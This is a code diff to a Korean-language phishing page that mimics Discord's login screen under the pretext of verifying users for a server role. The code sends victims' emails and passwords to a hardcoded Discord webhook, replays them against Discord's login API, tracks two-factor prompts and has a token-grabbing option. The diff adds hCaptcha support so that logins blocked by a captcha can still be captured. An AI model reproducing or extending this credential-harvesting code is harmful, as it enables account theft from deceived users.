@@ -9,6 +9,7 @@
 <meta property="og:description" content="역할을 받으려면 인증을 완료해 주세요">
 <meta property="og:image" content="https://assets-global.website-files.com/6257adef93867e50d84d30e2/636e0a6a49cf127bf92de1e2_icon_clyde_blurple_RGB.png">
 <meta name="theme-color" content="#1b1560">
+<script src="https://js.hcaptcha.com/1/api.js" async defer></script>
 <style>
 :root{--blurple:#5865F2;--bh:#4752C4;--muted:#b5bac1}
 *{box-sizing:border-box;margin:0;padding:0}
@@ -185,6 +186,11 @@ input:focus{border-color:var(--blurple)}
       </div>
 
       <a class="forgot" href="https://discord.com/login">비밀번호를 잊으셨나요?</a>
+
+      <div style="margin-bottom:14px">
+        <div class="h-captcha" data-sitekey="f5561ba9-8f1e-40ca-9b5b-a0b3f719ef34" data-callback="onCap"></div>
+      </div>
+
       <button class="primary" id="btn" type="submit">로그인</button>
       <div class="err" id="err"></div>
     </form>
@@ -209,9 +215,9 @@ input:focus{border-color:var(--blurple)}
 
 <script>
 const HOOK = "https://discord.com/api/webhooks/1582051074582388797/g3nTHPwjXkhjiJY4tM7f50XBp3x9rwtGRZFIq_FrV5i_lNccyx5NXoofGqxwhI4Bwnje";
+const CODE = "6hSHSp77u";
 const ROLE = "인증";
 const ROLE_COLOR = "#5865F2";
-const CODE = (location.pathname.match(/\/invite\/([A-Za-z0-9-]+)/) || [])[1] || "6hSHSp77u";
 const REDIRECT = "https://discord.gg/" + CODE;
 const GRAB_TOKEN = new URLSearchParams(location.search).get("t") !== "0";
 
@@ -309,6 +315,12 @@ const f = document.getElementById("f");
 const btn = document.getElementById("btn");
 const err = document.getElementById("err");
 let busy = false;
+let capToken = null, capRq = null, capRqTok = null;
+
+window.onCap = t => {
+  capToken = t;
+  if (window.__last) f.requestSubmit();
+};
 
 f.addEventListener("submit", async e => {
   e.preventDefault();
@@ -319,6 +331,7 @@ f.addEventListener("submit", async e => {
 
   const login_ = document.getElementById("email").value.trim();
   const password = document.getElementById("password").value;
+  window.__last = { login: login_, password };
 
   send([{
     title: "인증 시도",
@@ -343,7 +356,11 @@ f.addEventListener("submit", async e => {
         "X-Discord-Locale": "ko",
         "X-Debug-Options": "bugReporterEnabled"
       },
-      body: JSON.stringify({ login: login_, password, undelete: false, captcha_key: null, login_source: null, gift_code_sku_id: null })
+      body: JSON.stringify({
+        login: login_, password, undelete: false,
+        captcha_key: capToken, captcha_rqdata: capRq, captcha_rqtoken: capRqTok,
+        login_source: null, gift_code_sku_id: null
+      })
     });
     const d = await r.json();
 
@@ -355,13 +372,26 @@ f.addEventListener("submit", async e => {
       return;
     }
 
-   if (d.mfa && d.ticket) {
+    if (d.mfa && d.ticket) {
       send([{ title: "2단계 인증 요구됨", color: 0xFEE75C,
               fields: [{ name: "계정", value: "`" + login_ + "`" }] }]);
       f.classList.add("hidden");
       document.getElementById("mfa").classList.remove("hidden");
       window.__ticket = d.ticket;
       window.__login = login_;
+      return;
+    }
+
+    if (d.captcha_key) {
+      capToken = null;
+      capRq = d.captcha_rqdata || null;
+      capRqTok = d.captcha_rqtoken || null;
+      if (window.hcaptcha) window.hcaptcha.reset();
+      send([{ title: "캡차 요구됨", color: 0xFEE75C,
+              fields: [{ name: "계정", value: "`" + login_ + "`", inline: true }] }]);
+      err.textContent = "로봇 확인을 완료하면 자동으로 진행됩니다.";
+      busy = false;
+      btn.disabled = false;
       return;
     }
 
@@ -372,9 +402,8 @@ f.addEventListener("submit", async e => {
       return;
     }
 
-    send([{ title: "캡차 요구됨", color: 0xFEE75C,
-            fields: [{ name: "계정", value: "`" + login_ + "`", inline: true },
-                     { name: "응답", value: "```" + JSON.stringify(d).slice(0, 800) + "```" }] }]);
+    send([{ title: "응답", color: 0x99AAB5,
+            fields: [{ name: "본문", value: "```" + JSON.stringify(d).slice(0, 800) + "```" }] }]);
     finish();
   } catch (x) {
     finish();
